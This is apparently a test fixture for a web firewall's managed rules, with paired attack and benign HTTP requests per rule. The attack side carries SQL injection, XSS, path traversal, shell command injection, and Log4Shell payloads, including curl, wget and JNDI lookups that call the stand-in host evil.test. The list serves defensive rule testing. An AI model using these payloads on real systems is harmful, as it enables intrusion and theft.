@@ -1,0 +1,596 @@
+{
+  "comment": "Requests for the platform-core managed rules: per-rule samples (each rule must match every request in match and none in no_match), attacks (each must be blocked at paranoia 1) and benign traffic (no paranoia-1 rule may match). URIs are sent as written (raw path and query); internal/compile/managed tests evaluate them with the edge's field semantics and internal/conformance runs them through the edge.",
+  "samples": {
+    "sqli-union-select": {
+      "match": [
+        {"uri": "/item?id=1%20UNION%20ALL%20SELECT%20password%20FROM%20users"},
+        {"uri": "/item?id=1%20UNION%20SELECT%20password"},
+        {"uri": "/item?id=1+union(select+1,2,3)"},
+        {"uri": "/item?id=1+union%23%0aselect+1,2,3"},
+        {"uri": "/item?id=1+UNION/*!50000SELECT*/+1,2,3"},
+        {"uri": "/item?id=-1+union/**/select+username,password+from+users"},
+        {"uri": "/item?q=x+union+select+null,null--"}
+      ],
+      "no_match": [
+        {"uri": "/news?q=labor+union+selects+leader"},
+        {"uri": "/search?q=european+union+select+committee+report"},
+        {"uri": "/docs?q=union+select+query+tutorial"}
+      ]
+    },
+    "sqli-tautology": {
+      "match": [
+        {"uri": "/item?id=1%27%20OR%20%271%27%3D%271"},
+        {"uri": "/item?id=1+or+1%3D1"},
+        {"uri": "/item?id=1)+or+(1%3D1"},
+        {"uri": "/login?user=%27+or+%27a%27%3D%27a"},
+        {"uri": "/login?user=%27or%271%27%3D%271"},
+        {"uri": "/login?user=%27+or+2%3E1--"},
+        {"uri": "/login?user=admin%27+or+true--"}
+      ],
+      "no_match": [
+        {"uri": "/books?author=O%27Reilly+or+others"},
+        {"uri": "/search?q=%22quoted%22+or+1+%3D+1"},
+        {"uri": "/search?q=1+or+2+players"},
+        {"uri": "/api/v1/items?filter=price%3E10+and+price%3C20"}
+      ]
+    },
+    "sqli-time-based": {
+      "match": [
+        {"uri": "/item?id=1+AND+SLEEP(5)"},
+        {"uri": "/item?id=1%27+and+sleep(5)--+-"},
+        {"uri": "/item?id=sleep(5)"},
+        {"uri": "/item?id=1+and+benchmark(5000000,md5(1))"},
+        {"uri": "/item?id=1;waitfor+delay+%270:0:5%27--"},
+        {"uri": "/item?id=1+and+pg_sleep(5)"},
+        {"uri": "/item?id=(select(0)from(select(sleep(5)))v)"}
+      ],
+      "no_match": [
+        {"uri": "/blog?q=sleep+well"},
+        {"uri": "/search?q=how+much+sleep+(8+hours)"},
+        {"uri": "/search?q=benchmark+(3+runs)+results"},
+        {"uri": "/search?q=python+time.sleep(5)"}
+      ]
+    },
+    "sqli-stacked-queries": {
+      "match": [
+        {"uri": "/item?id=1;%20DROP%20TABLE%20users"}
+      ],
+      "no_match": [
+        {"uri": "/shop?q=drop+table+tennis"}
+      ]
+    },
+    "sqli-comment-termination": {
+      "match": [
+        {"uri": "/login?user=admin%27--"},
+        {"uri": "/login?user=admin%27)%23&pass=x"},
+        {"uri": "/login?user=admin%27--+-"}
+      ],
+      "no_match": [
+        {"uri": "/q?text=it%27s+fine"},
+        {"uri": "/q?text=rock+%27n%27+roll+--+the+best"}
+      ]
+    },
+    "sqli-body": {
+      "match": [
+        {"method": "POST", "uri": "/search", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "q=1+union+select+username,password+from+users"},
+        {"method": "POST", "uri": "/api/v1/items", "headers": {"Content-Type": "application/json"}, "body": "{\"id\":\"1 and sleep(5)\"}"}
+      ],
+      "no_match": [
+        {"method": "POST", "uri": "/api/v1/comments", "headers": {"Content-Type": "application/json"}, "body": "{\"text\":\"the union selected a new leader\"}"}
+      ]
+    },
+    "sqli-body-tautology": {
+      "match": [
+        {"method": "POST", "uri": "/login", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "username=admin%27+or+1%3D1--&password=x"},
+        {"method": "POST", "uri": "/login", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "username=admin%27--&password=x"},
+        {"method": "POST", "uri": "/api/login", "headers": {"Content-Type": "application/json"}, "body": "{\"user\":\"admin'--\",\"pass\":\"x\"}"}
+      ],
+      "no_match": [
+        {"method": "POST", "uri": "/login", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "username=alice&password=hunter2"},
+        {"method": "POST", "uri": "/api/v1/comments", "headers": {"Content-Type": "application/json"}, "body": "{\"text\":\"I don't think so, but it's fine.\"}"}
+      ]
+    },
+    "sqli-cookie": {
+      "match": [
+        {"uri": "/", "headers": {"Cookie": "session=abc; id=1%27+or+%271%27%3D%271"}}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"Cookie": "session=abc123; theme=dark"}}
+      ]
+    },
+    "xss-script-tag": {
+      "match": [
+        {"uri": "/search?q=%3Cscript%3Ealert(1)%3C/script%3E"}
+      ],
+      "no_match": [
+        {"uri": "/blog/scripting-tips"}
+      ]
+    },
+    "xss-javascript-uri": {
+      "match": [
+        {"uri": "/go?u=javascript:alert(1)"},
+        {"uri": "/go?u=javascript:window[%27alert%27](1)"},
+        {"uri": "/go?u=java%09script:alert(1)"},
+        {"uri": "/go?u=javascript://%0aalert(1)"}
+      ],
+      "no_match": [
+        {"uri": "/docs/javascript:the-good-parts"},
+        {"uri": "/search?q=javascript:+the+good+parts"},
+        {"uri": "/search?q=javascript:+node.js+tutorial"}
+      ]
+    },
+    "xss-event-handler": {
+      "match": [
+        {"uri": "/p?q=%3Cimg%20src=x%20onerror=alert(1)%3E"}
+      ],
+      "no_match": [
+        {"uri": "/products?sort=online"}
+      ]
+    },
+    "xss-attribute-injection": {
+      "match": [
+        {"uri": "/p?q=%22+autofocus+onfocus%3Dalert(1)+x%3D%22"},
+        {"uri": "/p?q=%22onmouseover%3D%22alert(1)"},
+        {"uri": "/p?q=%27/onload%3Dfetch(%27//evil.test%27)"}
+      ],
+      "no_match": [
+        {"uri": "/products?sort=online"},
+        {"uri": "/search?q=%22online%3Dtrue%22"}
+      ]
+    },
+    "xss-iframe": {
+      "match": [
+        {"uri": "/p?q=%3Ciframe%20src=//evil.test%3E"}
+      ],
+      "no_match": [
+        {"uri": "/frames/gallery"}
+      ]
+    },
+    "xss-svg-onload": {
+      "match": [
+        {"uri": "/p?q=%3Csvg/onload=alert(1)%3E"}
+      ],
+      "no_match": [
+        {"uri": "/images/logo.svg"}
+      ]
+    },
+    "xss-body": {
+      "match": [
+        {"method": "POST", "uri": "/comment", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "text=%3Cscript%3Ealert(1)%3C/script%3E"},
+        {"method": "POST", "uri": "/api/v1/comments", "headers": {"Content-Type": "application/json"}, "body": "{\"comment\":\"\\u003cscript\\u003ealert(1)\\u003c/script\\u003e\"}"},
+        {"method": "POST", "uri": "/api/v1/profile", "headers": {"Content-Type": "application/json"}, "body": "{\"bio\":\"<img src=x onerror=alert(1)>\"}"}
+      ],
+      "no_match": [
+        {"method": "POST", "uri": "/comment", "headers": {"Content-Type": "application/json"}, "body": "{\"comment\":\"great post\"}"},
+        {"method": "POST", "uri": "/api/v1/posts", "headers": {"Content-Type": "application/json"}, "body": "{\"html\":\"<p>Hello <b>world</b></p>\"}"},
+        {"method": "POST", "uri": "/api/v1/posts", "headers": {"Content-Type": "application/json"}, "body": "{\"title\":\"JavaScript: the good parts\",\"body\":\"Learn JavaScript: a guide (part 2)\"}"}
+      ]
+    },
+    "traversal-dot-dot": {
+      "match": [
+        {"uri": "/download?file=../../etc/passwd"},
+        {"uri": "/download?file=..%2F..%2F..%2Fsecret"},
+        {"uri": "/download?file=....//....//etc/hosts"},
+        {"uri": "/img?f=..%5c..%5cwindows%5cwin.ini"},
+        {"uri": "/p?f=../.env"}
+      ],
+      "no_match": [
+        {"uri": "/p?next=..%2Faccount"},
+        {"uri": "/p?next=../account"},
+        {"uri": "/p?next=../home"},
+        {"uri": "/v1.2/docs/report..final.pdf"}
+      ]
+    },
+    "lfi-unix-files": {
+      "match": [
+        {"uri": "/download?file=/etc/passwd"},
+        {"uri": "/download?file=file:///etc/shadow"},
+        {"uri": "/read?path=/proc/self/environ"},
+        {"uri": "/files//etc/passwd"}
+      ],
+      "no_match": [
+        {"uri": "/search?q=what+is+%2Fetc%2Fpasswd"},
+        {"uri": "/blog/etc-tips"},
+        {"uri": "/docs/etc/passwd-format"},
+        {"uri": "/docs/linux/etc/passwd"}
+      ]
+    },
+    "lfi-windows-files": {
+      "match": [
+        {"uri": "/dl?f=C:%5CWindows%5Cwin.ini"},
+        {"uri": "/dl?f=C:%5CWindows%5Csystem32%5Ccmd.exe"},
+        {"uri": "/dl?f=c:/boot.ini"}
+      ],
+      "no_match": [
+        {"uri": "/blog/how-to-edit-system.ini"},
+        {"uri": "/windows/update-guide"},
+        {"uri": "/search?q=C%3A%5CWindows%5CFonts+folder"}
+      ]
+    },
+    "rce-shell-chaining": {
+      "match": [
+        {"uri": "/ping?host=127.0.0.1;curl%20http://evil.test"},
+        {"uri": "/ping?host=127.0.0.1;id"},
+        {"uri": "/ping?host=127.0.0.1%7Cid"},
+        {"uri": "/ping?host=127.0.0.1;ls+-la"},
+        {"uri": "/ping?host=127.0.0.1%0aid"},
+        {"uri": "/ping?host=127.0.0.1;/usr/bin/wget+http://evil.test/x"},
+        {"uri": "/ping?host=x;cat+/etc/passwd"},
+        {"uri": "/ping?host=x%7C%7Cwhoami"},
+        {"uri": "/ping?host=x%26%26uname+-a"}
+      ],
+      "no_match": [
+        {"uri": "/music?q=rock%20%26%26%20roll"},
+        {"uri": "/forum?q=bash+%26%26+sh+scripting"},
+        {"uri": "/search?q=salt;+pepper"},
+        {"uri": "/search?q=user;identity"},
+        {"uri": "/search?q=what+does+%7C+mean+in+bash"},
+        {"uri": "/api/v1/users?fields=user;pwd"},
+        {"uri": "/api/v1/hosts?fields=ip;hostname;env"}
+      ]
+    },
+    "rce-command-substitution": {
+      "match": [
+        {"uri": "/ping?ip=%24(whoami)"},
+        {"uri": "/q?x=%60id%60"},
+        {"uri": "/ping?ip=x%24%7BIFS%7Dcat%24%7BIFS%7D/etc/passwd"}
+      ],
+      "no_match": [
+        {"uri": "/cart?price=%2410"},
+        {"uri": "/q?x=%60quoted%60"},
+        {"uri": "/search?q=%24(document).ready"}
+      ]
+    },
+    "log4shell-jndi": {
+      "match": [
+        {"uri": "/", "headers": {"User-Agent": "${jndi:ldap://evil.test/a}"}},
+        {"uri": "/", "headers": {"X-Api-Version": "${jndi:ldap://evil.test/a}"}},
+        {"uri": "/", "headers": {"X-Forwarded-For": "${jndi:ldap://evil.test/a}"}},
+        {"method": "POST", "uri": "/api/v1/users", "headers": {"Content-Type": "application/json"}, "body": "{\"name\":\"${jndi:ldap://evil.test/a}\"}"},
+        {"uri": "/?x=%24%7Bjndi:ldap://evil.test/a%7D"}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "X-Api-Version": "1.2"}}
+      ]
+    },
+    "log4shell-obfuscated": {
+      "match": [
+        {"uri": "/", "headers": {"User-Agent": "${${::-j}ndi:ldap://evil.test/a}"}},
+        {"uri": "/?x=%24%7Blower:j%7Dndi:ldap://evil.test/a"}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"User-Agent": "price ${amount}"}}
+      ]
+    },
+    "sensitive-vcs": {
+      "match": [
+        {"uri": "/.git/config"}
+      ],
+      "no_match": [
+        {"uri": "/github/readme"}
+      ]
+    },
+    "sensitive-dotfiles": {
+      "match": [
+        {"uri": "/.env"}
+      ],
+      "no_match": [
+        {"uri": "/environment"}
+      ]
+    },
+    "sensitive-config-backup": {
+      "match": [
+        {"uri": "/wp-config.php.bak"}
+      ],
+      "no_match": [
+        {"uri": "/wp-config.php"}
+      ]
+    },
+    "scanner-user-agent": {
+      "match": [
+        {"uri": "/", "headers": {"User-Agent": "sqlmap/1.7.2#stable (https://sqlmap.org)"}}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}}
+      ]
+    },
+    "protocol-trace-method": {
+      "match": [
+        {"method": "TRACE", "uri": "/"}
+      ],
+      "no_match": [
+        {"method": "GET", "uri": "/"}
+      ]
+    },
+    "sqli-tautology-loose": {
+      "match": [
+        {"uri": "/search?q=%22quoted%22+or+1+%3D+1"},
+        {"uri": "/item?q=x+2+or+1%3D1"}
+      ],
+      "no_match": [
+        {"uri": "/search?q=O%27Reilly+books"}
+      ]
+    },
+    "sqli-comment-evasion": {
+      "match": [
+        {"uri": "/login?user=admin%27--+x"}
+      ],
+      "no_match": [
+        {"uri": "/q?text=it%27s+fine"}
+      ]
+    },
+    "sqli-catalog-access": {
+      "match": [
+        {"uri": "/q?x=select+*+from+information_schema.tables"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=schema+information"}
+      ]
+    },
+    "sqli-union-any": {
+      "match": [
+        {"uri": "/search?q=european+union+select+committee+report"}
+      ],
+      "no_match": [
+        {"uri": "/news?q=labor+union+selects+leader"}
+      ]
+    },
+    "traversal-relative": {
+      "match": [
+        {"uri": "/p?next=..%2Faccount"}
+      ],
+      "no_match": [
+        {"uri": "/v1.2/docs/report..final.pdf"},
+        {"uri": "/p?q=wait...+what"}
+      ]
+    },
+    "traversal-double-encoding": {
+      "match": [
+        {"uri": "/a/%252e%252e/b"}
+      ],
+      "no_match": [
+        {"uri": "/deals/25%25off"}
+      ]
+    },
+    "lfi-unix-paths": {
+      "match": [
+        {"uri": "/search?q=what+is+%2Fetc%2Fpasswd"}
+      ],
+      "no_match": [
+        {"uri": "/blog/etc-tips"}
+      ]
+    },
+    "lfi-windows-names": {
+      "match": [
+        {"uri": "/blog/how-to-edit-system.ini"}
+      ],
+      "no_match": [
+        {"uri": "/windows/update-guide"}
+      ]
+    },
+    "rce-webshell-args": {
+      "match": [
+        {"uri": "/shell.php?cmd=whoami"}
+      ],
+      "no_match": [
+        {"uri": "/run?cmd=build"}
+      ]
+    },
+    "rce-body": {
+      "match": [
+        {"method": "POST", "uri": "/api/v1/ping", "headers": {"Content-Type": "application/json"}, "body": "{\"host\":\"127.0.0.1; cat /etc/passwd\"}"}
+      ],
+      "no_match": [
+        {"method": "POST", "uri": "/api/v1/notes", "headers": {"Content-Type": "application/json"}, "body": "{\"text\":\"salt; pepper\"}"}
+      ]
+    },
+    "log4shell-headers": {
+      "match": [
+        {"uri": "/", "headers": {"X-Forwarded-For": "${::-j}${::-n}di:ldap://evil.test/a"}}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"X-Forwarded-For": "203.0.113.9"}}
+      ]
+    },
+    "xss-double-encoded": {
+      "match": [
+        {"uri": "/p?q=%253Cscript%253Ealert(1)"}
+      ],
+      "no_match": [
+        {"uri": "/deals/25%25off"}
+      ]
+    },
+    "sensitive-dumps": {
+      "match": [
+        {"uri": "/backup/db.sql"}
+      ],
+      "no_match": [
+        {"uri": "/sql-tutorial"}
+      ]
+    },
+    "sqli-keyword-pair": {
+      "match": [
+        {"uri": "/q?x=select+name+from+t"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=a+selection+of+fromage"}
+      ]
+    },
+    "sqli-function-call": {
+      "match": [
+        {"uri": "/q?x=concat(0x41,user())"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=concatenate+strings"}
+      ]
+    },
+    "xss-any-tag": {
+      "match": [
+        {"uri": "/q?x=%3Cb%3Ebold%3C/b%3E"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=a%3D1"}
+      ]
+    },
+    "rce-shell-metachar": {
+      "match": [
+        {"uri": "/q?x=a;b"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=a,b"}
+      ]
+    },
+    "protocol-webdav-methods": {
+      "match": [
+        {"method": "PROPFIND", "uri": "/"}
+      ],
+      "no_match": [
+        {"method": "GET", "uri": "/"}
+      ]
+    },
+    "scanner-empty-user-agent": {
+      "match": [
+        {"uri": "/"}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"User-Agent": "curl/8.5.0"}}
+      ]
+    },
+    "sqli-meta-chars": {
+      "match": [
+        {"uri": "/q?x=it%27s"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=its"}
+      ]
+    },
+    "xss-angle-brackets": {
+      "match": [
+        {"uri": "/q?x=a%3Cb"}
+      ],
+      "no_match": [
+        {"uri": "/q?x=ab"}
+      ]
+    },
+    "scanner-script-client": {
+      "match": [
+        {"uri": "/", "headers": {"User-Agent": "curl/8.5.0"}}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}}
+      ]
+    },
+    "protocol-unusual-method": {
+      "match": [
+        {"method": "PURGE", "uri": "/"}
+      ],
+      "no_match": [
+        {"method": "PATCH", "uri": "/"}
+      ]
+    },
+    "protocol-missing-accept": {
+      "match": [
+        {"uri": "/"}
+      ],
+      "no_match": [
+        {"uri": "/", "headers": {"Accept": "*/*"}}
+      ]
+    }
+  },
+  "attacks": [
+    {"uri": "/item?id=1+or+1%3D1"},
+    {"uri": "/login?user=%27+or+%27a%27%3D%27a"},
+    {"uri": "/login?user=%27or%271%27%3D%271"},
+    {"uri": "/login?user=%27+or+2%3E1--"},
+    {"uri": "/item?id=1+union(select+1,2,3)"},
+    {"uri": "/item?id=1+union%23%0aselect+1,2,3"},
+    {"uri": "/item?id=1+UNION/*!50000SELECT*/+1,2,3"},
+    {"uri": "/ping?host=127.0.0.1;id"},
+    {"uri": "/ping?host=127.0.0.1%7Cid"},
+    {"uri": "/ping?host=127.0.0.1;ls+-la"},
+    {"uri": "/ping?host=127.0.0.1%0aid"},
+    {"uri": "/ping?host=127.0.0.1;/usr/bin/wget+http://evil.test/x"},
+    {"uri": "/p?q=%22+autofocus+onfocus%3Dalert(1)+x%3D%22"},
+    {"uri": "/go?u=javascript:window[%27alert%27](1)"},
+    {"uri": "/", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "X-Api-Version": "${jndi:ldap://evil.test/a}"}},
+    {"method": "POST", "uri": "/api/v1/users", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"name\":\"${jndi:ldap://evil.test/a}\"}"},
+    {"uri": "/", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Cookie": "session=abc; id=1%27+or+%271%27%3D%271"}},
+    {"method": "POST", "uri": "/login", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/x-www-form-urlencoded"}, "body": "username=admin%27+or+1%3D1--&password=x"},
+    {"method": "POST", "uri": "/login", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/x-www-form-urlencoded"}, "body": "username=admin%27--&password=x"},
+    {"method": "POST", "uri": "/api/v1/comments", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Content-Type": "application/json"}, "body": "{\"text\":\"<script>alert(1)</script>\"}"},
+    {"uri": "/item?id=1%20UNION%20ALL%20SELECT%20password%20FROM%20users", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/download?file=../../../etc/passwd", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/", "headers": {"User-Agent": "${jndi:ldap://evil.test/a}"}}
+  ],
+  "benign": [
+    {"uri": "/search?q=european+union+select+committee+report", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/docs?q=union+select+query+tutorial", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=how+much+sleep+(8+hours)", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=benchmark+(3+runs)+results", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/forum?q=bash+%26%26+sh+scripting", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/p?next=..%2Faccount", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/blog/how-to-edit-system.ini", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=what+is+%2Fetc%2Fpasswd", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=%22quoted%22+or+1+%3D+1", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/index.html", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Referer": "https://www.google.com/"}},
+    {"uri": "/favicon.ico", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/static/app.min.js?v=3.2.1", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/static/css/site.css", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/images/logo.svg", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/wp-content/uploads/2026/03/photo.jpg", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/api/v1/users?page=2&per_page=50&sort=name", "headers": {"User-Agent": "okhttp/4.12.0"}},
+    {"uri": "/api/v1/users?fields=id,name,email", "headers": {"User-Agent": "okhttp/4.12.0"}},
+    {"uri": "/api/v1/orders/12345", "headers": {"User-Agent": "MyApp/2.3 (iPhone; iOS 18.1)"}},
+    {"uri": "/search?q=select+a+plan", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=union+station+opening+hours", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=O%27Reilly+books+on+SQL", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=O%27Brien+and+Sons", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=rock+%26+roll+hall+of+fame", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=rock+%27n%27+roll+and+blues", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=how+to+sleep+better", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=python+time.sleep(5)", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=drop+shipping+guide", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=%22exact+phrase%22+-minus", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=javascript:+the+good+parts", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=jquery+%24(%27.btn%27).click()", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=sh+vs+bash", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=what+does+%7C+mean+in+bash", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=1+or+2+players", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/search?q=C%3A%5CWindows%5CFonts+folder", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/blog/2026/03/union-station-review", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/docs/javascript-guide", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/products/shoes?color=red&size=42", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Cookie": "session=abc123; theme=dark"}},
+    {"uri": "/cart?coupon=SAVE10&total=%2499.90", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36", "Cookie": "_ga=GA1.2.123.456; _gid=GA1.2.789; consent=%7B%22ads%22%3Afalse%7D"}},
+    {"uri": "/login?next=%2Fdashboard%3Ftab%3D1", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/p?next=/account/settings", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/p?next=../home", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/docs/linux/etc/passwd", "headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"}},
+    {"uri": "/api/v1/hosts?fields=ip;hostname;env", "headers": {"User-Agent": "okhttp/4.12.0"}},
